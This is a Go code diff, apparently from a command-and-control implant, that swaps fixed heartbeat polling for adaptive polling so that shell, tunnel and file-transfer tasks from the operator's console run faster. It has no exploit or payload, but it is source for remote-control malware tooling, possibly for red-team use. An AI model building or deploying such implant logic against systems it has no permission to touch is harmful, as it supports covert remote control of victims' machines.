@@ -381,7 +381,13 @@ func httpPollRun() {
 	hbInterval := jitteredInterval(interval)
 	// 首次心跳立即发出（与 TCP 主循环一致）：能力位只随心跳上报，拖一个完整心跳间隔
 	// 会让控制台先用 OS 兜底清单渲染操作面板。
-	lastHeartbeat := time.Now().Add(-hbInterval)
+	// 自适应轮询（v1.5.0 性能修复）：
+	// 旧实现无论有没有任务都按 implant.interval（默认 60s）睡，交互式操作要等下一次心跳，
+	// 表现就是"HTTP 模式什么都慢"。现在：
+	//   · 本次心跳拿到了任务或下行帧（shell/隧道/文件指令）→ 300ms 后立刻再拉一次；
+	//   · 连续空闲则指数退避（1s→2s→4s…，上限仍是 hbInterval），不增加常态流量。
+	nextPollAt := time.Now()
+	idleBackoff := time.Second
 	for {
 		if killDateReached() {
 			os.Exit(0)
@@ -392,8 +398,12 @@ func httpPollRun() {
 			continue
 		}
 
-		if time.Since(lastHeartbeat) < hbInterval {
-			time.Sleep(2 * time.Second)
+		if wait := time.Until(nextPollAt); wait > 0 {
+			// 分段睡眠：最长 500ms 醒一次，保证收到 shell/任务后能马上再拉
+			if wait > 500*time.Millisecond {
+				wait = 500 * time.Millisecond
+			}
+			time.Sleep(wait)
 			continue
 		}
 
@@ -409,8 +419,8 @@ func httpPollRun() {
 		if err != nil {
 			return // 心跳失败 → 重连
 		}
-		lastHeartbeat = time.Now()
 		hbInterval = jitteredInterval(interval)
+		active := false
 
 		if ack == nil {
 			continue
@@ -429,6 +439,9 @@ func httpPollRun() {
 		}
 
 		// 处理下行帧（shell / 隧道 / 文件上传指令）
+		if len(hb.Down) > 0 {
+			active = true
+		}
 		for _, b64f := range hb.Down {
 			raw, derr := base64.StdEncoding.DecodeString(b64f)
 			if derr != nil {
@@ -444,6 +457,9 @@ func httpPollRun() {
 		queue := hb.Tasks
 		if len(queue) == 0 && hb.HasTask && hb.Task != nil {
 			queue = []Task{*hb.Task}
+		}
+		if len(queue) > 0 {
+			active = true
 		}
 		for _, t := range queue {
 			result := executeTask(t)
@@ -464,6 +480,26 @@ func httpPollRun() {
 				time.Sleep(200 * time.Millisecond)
 				os.Exit(0)
 			}
+		}
+
+		// 有活动 → 快速追一次（交互操作秒回）；空闲 → 指数退避到 hbInterval
+		if active {
+			idleBackoff = time.Second
+			nextPollAt = time.Now().Add(300 * time.Millisecond)
+		} else {
+			// 空闲上限取 min(hbInterval, 10s)：60s 心跳间隔当"空闲轮询"用会让人以为掉线，
+			// 10s 对交互体验够用，流量也可接受（6 次/分钟/主机）。心跳判活仍按 hbInterval 走。
+			idleCap := hbInterval
+			if idleCap > 10*time.Second {
+				idleCap = 10 * time.Second
+			}
+			if idleBackoff < idleCap {
+				idleBackoff *= 2
+				if idleBackoff > idleCap {
+					idleBackoff = idleCap
+				}
+			}
+			nextPollAt = time.Now().Add(idleBackoff)
 		}
 	}
 }
